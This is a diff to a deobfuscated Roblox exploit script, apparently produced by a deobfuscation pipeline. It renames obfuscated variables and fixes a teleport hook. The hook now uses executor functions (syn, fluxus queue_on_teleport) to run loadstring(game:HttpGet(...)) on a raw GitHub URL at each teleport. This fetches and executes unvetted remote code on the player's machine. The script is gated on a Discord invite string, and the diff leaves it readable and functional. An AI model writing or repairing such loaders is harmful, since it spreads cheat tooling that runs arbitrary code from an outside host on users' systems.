@@ -1,7 +1,7 @@
 -- Deobfuscated MoonSec V3 script (SNOWBANK SCRIPTS v1.3.1)
 -- Rebuilt from the VM descriptor by the pipeline in pipeline/, then
 -- beautified: comments/parentheses normalized, round-trip verified.
-__secureeq = function(l_50_0, l_50_1)
+secureEquals = function(l_50_0, l_50_1)
     local l_50_5, l_50_6 = nil
     l_50_5 = 0
     local l_50_2, l_50_7 = nil
@@ -26,16 +26,16 @@ __secureeq = function(l_50_0, l_50_1)
     end
 end
 local l_0_0 = {}
-gFukBWyHMOtL = {}
+stringCache = {}
 if _ ~= "discord.gg/gQEH2uZxUk" then
     return
 end
-QuaGzRQn = function(l_18_0, l_18_1, l_18_2)
+decodeString = function(l_18_0, l_18_1, l_18_2)
     local l_18_9, l_18_10, l_18_11 = nil
-    l_18_9 = gFukBWyHMOtL
+    l_18_9 = stringCache
     l_18_9 = l_18_9[l_18_1]
     if l_18_9 then
-        l_18_9 = gFukBWyHMOtL
+        l_18_9 = stringCache
         l_18_9 = l_18_9[l_18_1]
         return l_18_9
     end
@@ -64,16 +64,14 @@ QuaGzRQn = function(l_18_0, l_18_1, l_18_2)
             l_18_13 = l_18_9 + l_18_2
             l_18_9 = l_18_13 % 256
         end
-        gFukBWyHMOtL[l_18_1] = l_18_10
+        stringCache[l_18_1] = l_18_10
     end
 end
 do
-    if (not syn or not syn.queue_on_teleport) and not queue_on_teleport and fluxus then
-        local l_0_1, l_0_2, l_0_3 = fluxus.queue_on_teleport
-    end
+    queueOnTeleport = syn and syn.queue_on_teleport or queue_on_teleport or fluxus and fluxus.queue_on_teleport
     game.Players.LocalPlayer.OnTeleport:Connect(function(l_2_0)
-        if l_2_0 == Enum.TeleportState.Started and l_0_r1 then
-            l_0_r1("loadstring(game:HttpGet(\'https://raw.githubusercontent.com/XCD7/x/main/x\'))()")
+        if l_2_0 == Enum.TeleportState.Started and queueOnTeleport then
+            queueOnTeleport("loadstring(game:HttpGet(\'https://raw.githubusercontent.com/XCD7/x/main/x\'))()")
         end
     end)
     local l_0_4 = nil
